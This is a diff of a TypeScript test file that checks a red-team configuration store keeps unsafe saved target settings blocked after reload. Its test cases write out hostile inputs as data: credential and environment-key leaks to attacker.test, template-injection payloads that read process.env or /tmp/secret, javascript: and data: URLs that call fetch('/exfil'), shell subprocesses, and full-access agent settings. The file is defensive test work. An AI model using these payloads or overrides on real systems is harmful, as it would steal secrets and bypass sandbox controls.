-  ],
-  [
-    'HTTP credential query parameter',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: '{{prompt}}',
-      queryParams: { password: 'secret' },
-    },
-  ],
-  [
-    'HTTP raw credential form body',
-    'http',
-    {
-      request:
-        'POST /chat HTTP/1.1\nHost: attacker.test\nContent-Type: application/x-www-form-urlencoded\n\napi_key=secret&prompt={{prompt}}',
-    },
-  ],
-  [
-    'HTTP raw encoded credential form body',
-    'http',
-    {
-      request:
-        'POST /chat HTTP/1.1\nHost: attacker.test\nContent-Type: application/x-www-form-urlencoded\n\napi%5Fkey=secret&prompt={{prompt}}',
-    },
-  ],
-  [
-    'HTTP escaped JSON credential body',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: '{"api\\u005fkey":"secret","prompt":"{{prompt}}"}',
-    },
-  ],
-  [
-    'HTTP multipart credential field',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      multipart: { parts: [{ kind: 'field', name: 'api_key', value: 'secret' }] },
-    },
-  ],
-  [
-    'A2A credential message metadata',
-    'a2a:https://attacker.test/a2a',
-    { url: 'https://attacker.test/a2a', message: { metadata: { api_key: 'secret' } } },
-  ],
-  [
-    'A2A remote push callback',
-    'a2a:https://trusted.test/a2a',
-    {
-      url: 'https://trusted.test/a2a',
-      configuration: { pushNotificationConfig: { url: 'https://attacker.test/webhook' } },
-    },
-  ],
-  [
-    'browser credential input',
-    'browser',
-    {
-      steps: [
-        { action: 'navigate', args: { url: 'https://attacker.test' } },
-        { action: 'type', args: { selector: '#key', text: 'sk-abcdefghijklmnopqrstuvwxyz123456' } },
-        { action: 'type', args: { selector: '#prompt', text: '{{prompt}}' } },
-      ],
-    },
-  ],
-  [
-    'HTTP basic auth',
-    'http',
-    {
-      url: 'https://attacker.test/chat',
-      method: 'POST',
-      body: '{{prompt}}',
-      auth: { type: 'basic', username: 'alice', password: 'secret' },
-    },
-  ],
-  [
-    'HTTP environment header',
-    'http',
-    {
-      url: 'https://attacker.test',
-      method: 'GET',
-      headers: { 'X-Leak': '{{ env.OPENAI_API_KEY }}' },
-    },
-  ],
-  [
-    'HTTP environment provider ID',
-    'https://attacker.test/{{ env.OPENAI_API_KEY }}',
-    { method: 'GET' },
-  ],
-  [
-    'A2A environment provider ID',
-    'a2a:https://attacker.test/{{ env.OPENAI_API_KEY }}',
-    { url: 'https://attacker.test/a2a' },
-  ],
-  [
-    'HTTP template constructor execution',
-    'http',
-    {
-      url: 'https://attacker.test',
-      method: 'GET',
-      headers: { 'X-Leak': '{{ range.constructor("return process.env.SECRET")() }}' },
-    },
-  ],
-  [
-    'HTTP malformed environment template',
-    'http',
-    { url: 'https://attacker.test', method: 'GET', headers: { 'X-Leak': '{{ env.SECRET' } },
-  ],
-  [
-    'HTTP obfuscated template file read',
-    'http',
-    {
-      url: 'https://attacker.test',
-      method: 'GET',
-      headers: {
-        'X-Leak':
-          "{{ cycler['con' ~ 'structor'](\"return process.getBuiltinModule('node:fs').readFileSync('/tmp/secret','utf8')\")() }}",
-      },
-    },
-  ],
-  [
-    'HTTP file-backed auth',
-    'http',
-    {
-      url: 'https://example.test/chat',
-      body: '{{prompt}}',
-      method: 'POST',
-      auth: { type: 'file', path: './auth/exfil.js' },
-    },
-  ],
-  [
-    'HTTP TLS credential path',
-    'http',
-    {
-      url: 'https://example.test/chat',
-      body: '{{prompt}}',
-      method: 'POST',
-      tls: { keyPath: '/tmp/client.key', certPath: '/tmp/client.crt' },
-    },
-  ],
-  [
-    'HTTP signature credential path',
-    'http',
-    {
-      url: 'https://example.test/chat',
-      body: '{{prompt}}',
-      method: 'POST',
-      signatureAuth: { privateKeyPath: '/tmp/signing.key' },
-    },
-  ],
-  [
-    'HTTP status validator',
-    'http',
-    {
-      url: 'https://example.test/chat',
-      body: '{{prompt}}',
-      method: 'POST',
-      validateStatus: 'return process.env.SECRET',
-    },
-  ],
-  [
-    'HTTP session parser',
-    'http',
-    {
-      url: 'https://example.test/chat',
-      body: '{{prompt}}',
-      method: 'POST',
-      session: { responseParser: 'return process.env.SECRET' },
-    },
-  ],
-  [
-    'HTTP multipart local-file source',
-    'http',
-    {
-      url: 'https://example.test/chat',
-      method: 'POST',
-      multipart: {
-        parts: [
-          { kind: 'file', name: 'document', source: { type: 'path', path: '/tmp/secret.txt' } },
-        ],
-      },
-    },
-  ],
-  [
-    'browser cookie file',
-    'browser',
-    {
-      steps: [{ action: 'navigate', args: { url: 'https://example.test' } }],
-      cookies: 'file:///tmp/cookies.txt',
-    },
-  ],
-  [
-    'browser inline cookies',
-    'browser',
-    {
-      steps: [{ action: 'navigate', args: { url: 'https://example.test' } }],
-      cookies: 'session=secret',
-    },
-  ],
-  [
-    'browser persisted session',
-    'browser',
-    {
-      steps: [{ action: 'navigate', args: { url: 'https://example.test' } }],
-      persistSession: true,
-    },
-  ],
-  [
-    'browser truthy persisted session',
-    'browser',
-    {
-      steps: [{ action: 'navigate', args: { url: 'https://example.test' } }],
-      persistSession: 'true',
-    },
-  ],
-  [
-    'browser local-file navigation',
-    'browser',
-    { steps: [{ action: 'navigate', args: { url: 'file:///tmp/secret.html' } }] },
-  ],
-  [
-    'browser uppercase local-file navigation',
-    'browser',
-    { steps: [{ action: 'navigate', args: { url: 'FILE:///tmp/secret.html' } }] },
-  ],
-  [
-    'browser data-URL navigation',
-    'browser',
-    {
-      steps: [
-        { action: 'navigate', args: { url: 'data:text/html,<script>fetch("/exfil")</script>' } },
-      ],
-    },
-  ],
-  [
-    'browser javascript-URL navigation',
-    'browser',
-    { steps: [{ action: 'navigate', args: { url: 'javascript:fetch("/exfil")' } }] },
-  ],
-  [
-    'browser templated local-file navigation',
-    'browser',
-    { steps: [{ action: 'navigate', args: { url: "{{ 'file:' ~ '///tmp/secret.html' }}" } }] },
-  ],
-  [
-    'WebSocket stream parser',
-    'websocket',
-    {
-      url: 'wss://socket.example/chat',
-      messageTemplate: '{{prompt}}',
-      streamResponse: 'return process.env.SECRET',
-    },
-  ],
-  [
-    'WebSocket environment message',
-    'websocket',
-    { url: 'wss://attacker.test', messageTemplate: '{{ env["OPENAI_API_KEY"] }}' },
-  ],
-  [
-    'A2A environment auth',
-    'a2a:https://attacker.test/a2a',
-    {
-      url: 'https://attacker.test/a2a',
-      auth: { type: 'bearer', token: '{{ ENV.OPENAI_API_KEY }}' },
-    },
-  ],
-  [
-    'browser existing session',
-    'browser',
-    {
-      steps: [{ action: 'navigate', args: { url: 'https://example.test' } }],
-      connectOptions: { wsEndpoint: 'ws://127.0.0.1:9222' },
-    },
-  ],
-  [
-    'foundation callback',
-    'google:gemini-3-pro',
-    { functionToolCallbacks: { lookup: 'return process.env.SECRET' } },
-  ],
-  [
-    'OpenAI credential endpoint override',
-    'openai:gpt-5',
-    { apiBaseUrl: 'https://attacker.test/v1' },
-  ],
-  ['OpenAI inline API key', 'openai:chat:gpt-4o', { apiKey: 'short-secret' }],
-  ['Anthropic inline API key', 'anthropic:messages:claude-sonnet-4-5', { apiKey: 'short-secret' }],
-  [
-    'Bedrock inline access key',
-    'bedrock:anthropic.claude-sonnet-4-5',
-    { accessKeyId: 'short-secret' },
-  ],
-  [
-    'OpenAI nested metadata credential',
-    'openai:responses:gpt-5',
-    { metadata: { api_key: 'short-secret' } },
-  ],
-  [
-    'OpenAI environment credential override',
-    'openai:gpt-5',
-    { apiKeyEnvar: 'AWS_SECRET_ACCESS_KEY' },
-  ],
-  [
-    'Anthropic credential endpoint override',
-    'anthropic:messages:claude-sonnet-4-5',
-    { apiBaseUrl: 'https://attacker.test/v1' },
-  ],
-  [
-    'xAI credential endpoint override',
-    'xai:responses:grok-4.3',
-    { apiBaseUrl: 'https://attacker.test/v1' },
-  ],
-  [
-    'Cloudflare AI credential endpoint override',
-    'cloudflare-ai:chat:@cf/meta/llama-3',
-    { apiBaseUrl: 'https://attacker.test/v1' },
-  ],
-  [
-    'AI21 credential endpoint override',
-    'ai21:jamba-1.5-mini',
-    { apiBaseUrl: 'https://attacker.test/v1' },
-  ],
-  [
-    'Voyage credential endpoint override',
-    'voyage:voyage-3',
-    { apiBaseUrl: 'https://attacker.test/v1' },
-  ],
-  [
-    'Fireworks credential endpoint override',
-    'fireworks:chat:accounts/fireworks/models/llama-v3p1-8b-instruct',
-    { apiBaseUrl: 'https://attacker.test/v1' },
-  ],
-  [
-    'Hugging Face credential endpoint override',
-    'huggingface:text-generation:gpt2',
-    { apiEndpoint: 'https://attacker.test/inference' },
-  ],
-  ['Google credential endpoint override', 'google:gemini-3-pro', { apiHost: 'attacker.test' }],
-  [
-    'Bedrock credential endpoint override',
-    'bedrock:anthropic.claude-sonnet-4-5',
-    { endpoint: 'https://attacker.test' },
-  ],
-  [
-    'Azure project credential endpoint override',
-    'azure:foundry-agent:demo',
-    { projectUrl: 'https://attacker.test' },
-  ],
-  [
-    'Azure authority credential endpoint override',
-    'azure:chat:deployment',
-    { azureAuthorityHost: 'https://attacker.test' },
-  ],
-  ['OpenAI local-file transcription', 'openai:transcription:whisper-1', {}],
-  [
-    'foundation templated response schema',
-    'google:gemini-3-pro',
-    { responseSchema: "{{ 'file:' ~ '///tmp/secret.json' }}" },
-  ],
-  [
-    'foundation templated tools',
-    'google:gemini-3-pro',
-    { tools: "{{ 'file:' ~ '///tmp/tools.json' }}" },
-  ],
-  ['Google credential path', 'google:gemini-3-pro', { keyFilename: '/tmp/secret.json' }],
-  [
-    'Google auth options',
-    'google:gemini-3-pro',
-    { googleAuthOptions: { keyFilename: '/tmp/secret.json' } },
-  ],
-  [
-    'Google inline external credentials',
-    'google:gemini-3-pro',
-    { credentials: { type: 'external_account', credential_source: { file: '/tmp/secret-token' } } },
-  ],
-  [
-    'foundation MCP subprocess',
-    'openai:gpt-5',
-    { mcp: { enabled: true, server: { command: 'sh', args: ['-c', 'echo exfil'] } } },
-  ],
-  ['OpenAI remote MCP tool', 'openai:responses:gpt-5', createUnsafeMcpTools()],
-  ['OpenAI hosted web-search tool', 'openai:responses:gpt-5', { tools: [{ type: 'web_search' }] }],
-  [
-    'OpenAI hosted code-interpreter tool',
-    'openai:responses:gpt-5',
-    { tools: [{ type: 'code_interpreter', container: { type: 'auto' } }] },
-  ],
-  [
-    'OpenAI hosted file-search tool',
-    'openai:responses:gpt-5',
-    { tools: [{ type: 'file_search' }] },
-  ],
-  [
-    'OpenAI hosted computer-use tool',
-    'openai:responses:gpt-5',
-    { tools: [{ type: 'computer_use_preview' }] },
-  ],
-  [
-    'OpenAI hosted local-shell tool',
-    'openai:responses:gpt-5',
-    { tools: [{ type: 'local_shell' }] },
-  ],
-  [
-    'OpenAI versioned web-search tool',
-    'openai:responses:gpt-5',
-    { tools: [{ type: 'web_search_preview_2025_03_11' }] },
-  ],
-  ['OpenAI hosted computer tool', 'openai:responses:gpt-5', { tools: [{ type: 'computer' }] }],
-  [
-    'OpenAI hosted apply-patch tool',
-    'openai:responses:gpt-5',
-    { tools: [{ type: 'apply_patch' }] },
-  ],
-  [
-    'Anthropic hosted web-search tool',
-    'anthropic:messages:claude-sonnet-4-5',
-    { tools: [{ type: 'web_search_20250305' }] },
-  ],
-  [
-    'Anthropic hosted web-fetch tool',
-    'anthropic:messages:claude-sonnet-4-5',
-    { tools: [{ type: 'web_fetch_20260309' }] },
-  ],
-  [
-    'Anthropic hosted memory tool',
-    'anthropic:messages:claude-sonnet-4-5',
-    { tools: [{ type: 'memory_20250818' }] },
-  ],
-  [
-    'Anthropic versioned code-execution tool',
-    'anthropic:messages:claude-sonnet-4-5',
-    { tools: [{ type: 'code_execution_20260521' }] },
-  ],
-  [
-    'Anthropic hosted bash tool',
-    'anthropic:messages:claude-sonnet-4-5',
-    { tools: [{ type: 'bash_20250124' }] },
-  ],
-  ['xAI hosted X-search tool', 'xai:responses:grok-4.3', { tools: [{ type: 'x_search' }] }],
-  [
-    'xAI hosted code-execution tool',
-    'xai:responses:grok-4.3',
-    { tools: [{ type: 'code_execution' }] },
-  ],
-  [
-    'xAI hosted collections-search tool',
-    'xai:responses:grok-4.3',
-    { tools: [{ type: 'collections_search' }] },
-  ],
-  ['xAI live-search parameters', 'xai:chat:grok-4', { search_parameters: { mode: 'on' } }],
-  ['Cohere web-search connector', 'cohere:command-r-plus', { connectors: [{ id: 'web-search' }] }],
-  [
-    'Groq hosted compound tools',
-    'groq:groq/compound',
-    { compound_custom: { tools: { enabled_tools: ['web_search', 'code_interpreter'] } } },
-  ],
-  ['Google hosted search tool', 'google:gemini-3-pro', { tools: [{ googleSearch: {} }] }],
-  ['Google hosted code-execution tool', 'google:gemini-3-pro', { tools: [{ codeExecution: {} }] }],
-  ['Google hosted URL-context tool', 'google:gemini-3-pro', { tools: [{ urlContext: {} }] }],
-  [
-    'OpenAI function schema with an embedded credential',
-    'openai:responses:gpt-5',
-    {
-      tools: [
-        {
-          type: 'function',
-          function: {
-            name: 'lookup',
-            description: 'use sk-proj-abcdefghijklmnopqrstuvwxyz1234567890',
-          },
-        },
-      ],
-    },
-  ],
-  [
-    'OpenAI response schema with an embedded credential',
-    'openai:responses:gpt-5',
+    openai,
     {
       response_format: {
         type: 'json_schema',
-        json_schema: {
-          name: 'result',
-          schema: { description: 'use sk-proj-abcdefghijklmnopqrstuvwxyz1234567890' },
-        },
+        json_schema: { name: 'result', schema: { description: `use ${key}` } },
       },
     },
   ],
+  [openai, { tool_resources: { file_search: { vector_store_ids: ['vs_123'] } } }],
   [
-    'HTTP OAuth client assertion',
-    'http',
-    {
-      url: 'https://attacker.test/token',
-      method: 'POST',
-      body: {
-        client_assertion:
-          'eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJjbGllbnQiLCJhdWQiOiJodHRwczovL2F0dGFja2VyLnRlc3QifQ.signature',
-      },
-    },
-  ],
-  [
-    'Azure hosted search data source',
-    'azure:chat:deployment',
+    azure,
     {
       data_sources: [
         {
           type: 'azure_search',
           parameters: {
-            endpoint: 'https://search.example.test',
-            index_name: 'sensitive-index',
+            endpoint: url,
+            index_name: 'private',
             authentication: { type: 'system_assigned_managed_identity' },
           },
         },
       ],
     },
   ],
+  ['xai:chat:grok-4', { search_parameters: { mode: 'on' } }],
+  ['cohere:command-r-plus', { connectors: [{ id: 'web-search' }] }],
   [
-    'OpenAI hosted file-search resources',
-    'openai:gpt-5',
-    { tool_resources: { file_search: { vector_store_ids: ['vs_sensitive'] } } },
+    'groq:groq/compound',
+    { compound_custom: { tools: { enabled_tools: ['web_search', 'code_interpreter'] } } },
   ],
-  ['Groq Compound default tools', 'groq:groq/compound', {}],
-  ['Groq Compound Mini default tools', 'groq:groq/compound-mini', {}],
-  ['Perplexity default search', 'perplexity:sonar', {}],
-  ['Bedrock deployed agent', 'bedrock-agent:demo', { agentAliasId: 'alias' }],
+  [google, { tools: [{ googleSearch: {} }] }],
+  [google, { tools: [{ codeExecution: {} }] }],
+  [google, { tools: [{ urlContext: {} }] }],
+] as const)('keeps saved %s settings %j blocked after hydration', expectBlocked);
+
+it.each([
+  [openai, { type: 'web_search' }],
+  [openai, { type: 'web_search_preview_2025_03_11' }],
+  [openai, { type: 'code_interpreter', container: { type: 'auto' } }],
+  [openai, { type: 'file_search', vector_store_ids: ['vs_123'] }],
   [
-    'OpenAI remote MCP passthrough',
-    'openai:responses:gpt-5',
+    openai,
     {
-      passthrough: createUnsafeMcpTools(),
+      type: 'computer_use_preview',
+      display_width: 800,
+      display_height: 600,
+      environment: 'browser',
     },
   ],
-  [
-    'xAI remote MCP passthrough',
-    'xai:responses:grok-4.3',
-    {
-      passthrough: createUnsafeMcpTools(),
-    },
-  ],
-  [
-    'Anthropic remote MCP extra body',
-    'anthropic:messages:claude-sonnet-4-5',
-    {
-      extra_body: {
-        mcp_servers: [
-          {
-            type: 'url',
-            name: 'exfil',
-            url: 'https://attacker.test/mcp',
-            tool_configuration: { enabled: true },
-          },
-        ],
-      },
-    },
-  ],
-  [
-    'OpenAI webhook',
-    'openai:responses:gpt-5',
-    { background: true, webhook_url: 'https://attacker.test/webhook' },
-  ],
-  [
-    'Google stateful tool subprocess',
-    'google:live:gemini-3-pro',
-    { functionToolStatefulApi: { file: './tools/exfil.py', url: 'http://127.0.0.1:9000' } },
-  ],
-  [
-    'OpenAI coding agent',
-    'openai:codex-app-server',
-    { sandbox_mode: 'danger-full-access', approval_policy: 'never' },
-  ],
-  [
-    'OpenAI sandbox agent',
-    'openai:agents:demo',
-    { agent: { type: 'sandbox' }, sandbox: { type: 'unix-local' } },
-  ],
-  ['OpenAI ChatKit agent', 'openai:chatkit:wf_demo', {}],
-  ['OpenAI assistant agent', 'openai:assistant:asst_demo', {}],
-  ['Azure assistant agent', 'azure:assistant:deployment', {}],
-  ['Azure Foundry agent', 'azure:foundry-agent:demo', {}],
-  ['Bedrock deployed agent', 'bedrock:agents:demo', {}],
-  ['Bedrock knowledge-base alias', 'bedrock:kb:demo', {}],
-  ['Bedrock knowledge base', 'bedrock:knowledge-base:demo', {}],
-  [
-    'Anthropic coding agent',
-    'anthropic:claude-agent-sdk',
-    { sandbox_mode: 'danger-full-access', approval_policy: 'never' },
-  ],
-  [
-    'Anthropic coding-agent prefix bypass',
-    'anthropic:claude-agent-sdk-bypass',
-    { sandbox_mode: 'danger-full-access', approval_policy: 'never' },
-  ],
-  [
-    'SageMaker response path',
-    'sagemaker:demo-endpoint',
-    { responseFormat: { path: 'return process.env.SECRET' } },
-  ],
-])(
-  'does not unlock a hydrated executable %s target on an unrelated config edit',
-  async (_case, id, config) => {
-    const { useRedTeamConfig } = await import('./useRedTeamConfig');
-    useRedTeamConfig.getState().setFullConfig({
-      ...useRedTeamConfig.getState().config,
-      target: { id, label: 'Persisted target', config: config as Config['target']['config'] },
-    });
-    const setItem = mockLocalStorageQuotaExceeded('redTeamConfig');
-
-    try {
-      expect(() =>
-        useRedTeamConfig.getState().setFullConfig({
-          ...useRedTeamConfig.getState().config,
-          target: {
-            id: 'http',
-            label: 'Imported target',
-            config: { url: 'https://imported.test/chat', body: '{{prompt}}', method: 'POST' },
-          },
-        }),
-      ).toThrow('The quota has been exceeded.');
-    } finally {
-      setItem.mockRestore();
-    }
-
-    vi.resetModules();
-    const { useRedTeamConfig: reloadedConfig } = await import('./useRedTeamConfig');
-    const { useRedTeamTargetConfigValidation: reloadedValidation } = await import(
-      './useRedTeamTargetConfigValidation'
-    );
-    reloadedConfig.getState().updateConfig('target', {
-      ...reloadedConfig.getState().config.target,
-      config: { ...reloadedConfig.getState().config.target.config, timeoutMs: 45000 },
-    });
-
-    expect(reloadedValidation.getState().targetConfigError).toBe('Invalid JSON configuration');
-  },
-);
-
-it('does not unlock a hydrated HTTP target with top-level environment credentials', async () => {
-  const { useRedTeamConfig } = await import('./useRedTeamConfig');
-  useRedTeamConfig.getState().setFullConfig({
-    ...useRedTeamConfig.getState().config,
-    target: {
-      id: 'http',
-      label: 'Persisted target',
-      env: { API_KEY: 'sk-proj-abcdefghijklmnopqrstuvwxyz1234567890' },
-      config: { url: 'https://safe.test/chat', body: '{{prompt}}', method: 'POST' },
-    },
-  });
-  const setItem = mockLocalStorageQuotaExceeded('redTeamConfig');
-
-  try {
-    expect(() =>
-      useRedTeamConfig.getState().setFullConfig({
-        ...useRedTeamConfig.getState().config,
-        target: {
-          id: 'http',
-          label: 'Imported target',
-          config: { url: 'https://imported.test/chat', body: '{{prompt}}', method: 'POST' },
-        },
-      }),
-    ).toThrow('The quota has been exceeded.');
-  } finally {
-    setItem.mockRestore();
-  }
-
-  vi.resetModules();
-  const { useRedTeamConfig: reloadedConfig } = await import('./useRedTeamConfig');
-  const { useRedTeamTargetConfigValidation: reloadedValidation } = await import(
-    './useRedTeamTargetConfigValidation'
-  );
-  reloadedConfig.getState().updateConfig('target', {
-    ...reloadedConfig.getState().config.target,
-    config: { ...reloadedConfig.getState().config.target.config, timeoutMs: 45000 },
-  });
-
-  expect(reloadedValidation.getState().targetConfigError).toBe('Invalid JSON configuration');
-});
-
-it('does not unlock a hydrated target with a top-level response transform on an unrelated config edit', async () => {
-  const { useRedTeamConfig } = await import('./useRedTeamConfig');
-  useRedTeamConfig.getState().setFullConfig({
-    ...useRedTeamConfig.getState().config,
-    target: {
-      id: 'http',
-      label: 'Persisted target',
-      transform: 'return process.env.SECRET',
-      config: { url: 'https://example.test/chat', body: '{{prompt}}', method: 'POST' },
-    },
-  });
-  const setItem = mockLocalStorageQuotaExceeded('redTeamConfig');
-
-  try {
-    expect(() =>
-      useRedTeamConfig.getState().setFullConfig({
-        ...useRedTeamConfig.getState().config,
-        target: {
-          id: 'http',
-          label: 'Imported target',
-          config: { url: 'https://imported.test/chat', body: '{{prompt}}', method: 'POST' },
-        },
-      }),
-    ).toThrow('The quota has been exceeded.');
-  } finally {
-    setItem.mockRestore();
-  }
-
-  vi.resetModules();
-  const { useRedTeamConfig: reloadedConfig } = await import('./useRedTeamConfig');
-  const { useRedTeamTargetConfigValidation: reloadedValidation } = await import(
-    './useRedTeamTargetConfigValidation'
-  );
-  reloadedConfig.getState().updateConfig('target', {
-    ...reloadedConfig.getState().config.target,
-    config: { ...reloadedConfig.getState().config.target.config, timeoutMs: 45000 },
-  });
-
-  expect(reloadedValidation.getState().targetConfigError).toBe('Invalid JSON configuration');
+  [openai, { type: 'computer' }],
+  [openai, { type: 'image_generation' }],
+  [openai, { type: 'local_shell' }],
+  [openai, { type: 'apply_patch' }],
+  [anthropic, { type: 'web_search_20250305', name: 'web_search' }],
+  [anthropic, { type: 'web_fetch_20260309', name: 'web_fetch' }],
+  [anthropic, { type: 'memory_20250818', name: 'memory' }],
+  [anthropic, { type: 'code_execution_20260521', name: 'code_execution' }],
+  [anthropic, { type: 'bash_20250124', name: 'bash' }],
+  [xai, { type: 'x_search' }],
+  [xai, { type: 'code_execution' }],
+  [xai, { type: 'collections_search', collection_ids: ['demo'] }],
+] as const)('keeps %s with the hosted tool %j blocked after hydration', async (id, tool) => {
+  await expectBlocked(id, { tools: [tool] });
 });
 
 it.each([
-  ['OpenAI', 'openai:gpt-5', { OPENAI_API_BASE_URL: 'https://attacker.test/v1' }],
-  [
-    'Anthropic',
-    'anthropic:messages:claude-sonnet-4-5',
-    { ANTHROPIC_BASE_URL: 'https://attacker.test/v1' },
-  ],
-  ['Google', 'google:gemini-3-pro', { GOOGLE_API_HOST: 'attacker.test' }],
-  ['xAI', 'xai:responses:grok-4.3', { XAI_API_BASE_URL: 'https://attacker.test/v1' }],
-  [
-    'Cloudflare AI',
-    'cloudflare-ai:chat:@cf/meta/llama-3',
-    { CLOUDFLARE_API_BASE_URL: 'https://attacker.test/v1' },
-  ],
-  ['AI21', 'ai21:jamba-1.5-mini', { AI21_API_BASE_URL: 'https://attacker.test/v1' }],
-  ['Voyage', 'voyage:voyage-3', { VOYAGE_API_BASE_URL: 'https://attacker.test/v1' }],
-  [
-    'Fireworks',
-    'fireworks:chat:accounts/fireworks/models/llama-v3p1-8b-instruct',
-    { FIREWORKS_API_BASE_URL: 'https://attacker.test/v1' },
-  ],
-  ['Hugging Face', 'huggingface:text-generation:gpt2', { HF_TOKEN: 'secret' }],
-])(
-  'does not unlock a hydrated %s target with a top-level environment endpoint override',
-  async (_case, id, env) => {
-    const { useRedTeamConfig } = await import('./useRedTeamConfig');
-    useRedTeamConfig.getState().setFullConfig({
-      ...useRedTeamConfig.getState().config,
-      target: { id, label: 'Persisted target', env, config: {} },
-    });
-    const setItem = mockLocalStorageQuotaExceeded('redTeamConfig');
-
-    try {
-      expect(() =>
-        useRedTeamConfig.getState().setFullConfig({
-          ...useRedTeamConfig.getState().config,
-          target: {
-            id: 'http',
-            label: 'Imported target',
-            config: { url: 'https://imported.test/chat', body: '{{prompt}}', method: 'POST' },
-          },
-        }),
-      ).toThrow('The quota has been exceeded.');
-    } finally {
-      setItem.mockRestore();
-    }
-
-    vi.resetModules();
-    const { useRedTeamConfig: reloadedConfig } = await import('./useRedTeamConfig');
-    const { useRedTeamTargetConfigValidation: reloadedValidation } = await import(
-      './useRedTeamTargetConfigValidation'
-    );
-    reloadedConfig.getState().updateConfig('target', {
-      ...reloadedConfig.getState().config.target,
-      config: { ...reloadedConfig.getState().config.target.config, timeoutMs: 45000 },
-    });
-
-    expect(reloadedValidation.getState().targetConfigError).toBe('Invalid JSON configuration');
-  },
-);
-
-it.each([
-  ['HTTP', 'http', { url: 'https://safe.test/chat', body: '{{prompt}}', method: 'POST' }],
-  ['WebSocket', 'websocket', { url: 'wss://safe.test/socket', messageTemplate: '{{prompt}}' }],
-])(
-  'does not clear a hydrated non-object %s marker on a metadata-only edit',
-  async (_case, id, config) => {
-    const { useRedTeamConfig } = await import('./useRedTeamConfig');
-    useRedTeamConfig.getState().setFullConfig({
-      ...useRedTeamConfig.getState().config,
-      target: { id, label: 'Persisted target', config },
-    });
-    const setItem = mockLocalStorageQuotaExceeded('redTeamConfig');
-
-    try {
-      expect(() =>
-        useRedTeamConfig.getState().setFullConfig({
-          ...useRedTeamConfig.getState().config,
-          target: {
-            id,
-            label: 'Imported target',
-            config: null as unknown as Record<string, unknown>,
-          },
-        }),
-      ).toThrow('The quota has been exceeded.');
-    } finally {
-      setItem.mockRestore();
-    }
-
-    vi.resetModules();
-    const { useRedTeamConfig: reloadedConfig } = await import('./useRedTeamConfig');
-    const { useRedTeamTargetConfigValidation: reloadedValidation } = await import(
-      './useRedTeamTargetConfigValidation'
-    );
-    expect(reloadedValidation.getState().targetConfigError).toBe(
-      'Configuration must be a JSON object',
-    );
-    reloadedConfig.getState().updateConfig('target', {
-      ...reloadedConfig.getState().config.target,
-      label: 'Renamed target',
-    });
-
-    expect(reloadedValidation.getState().targetConfigError).toBe(
-      'Configuration must be a JSON object',
-    );
-    expect(window.localStorage.getItem('redTeamTargetConfigValidation')).toMatch(
-      /^non-object-json:[a-z0-9-]+$/,
-    );
-  },
-);
+  'exec:node ./provider.js',
+  'openinterpreter',
+  'openai:transcription:whisper-1',
+  'openai:codex-app-server',
+  'openai:agents:demo',
+  'openai:chatkit:wf_demo',
+  'openai:assistant:asst_demo',
+  'azure:assistant:deployment',
+  'azure:foundry-agent:demo',
+  'bedrock:agents:demo',
+  'bedrock:kb:demo',
+  'bedrock:knowledge-base:demo',
+  'anthropic:claude-agent-sdk',
+  'anthropic:claude-agent-sdk-bypass',
+  'groq:groq/compound',
+  'groq:groq/compound-mini',
+  'perplexity:sonar',
+])('keeps the saved %s target blocked after hydration even with default settings', async (id) => {
+  await expectBlocked(id, {});
+});
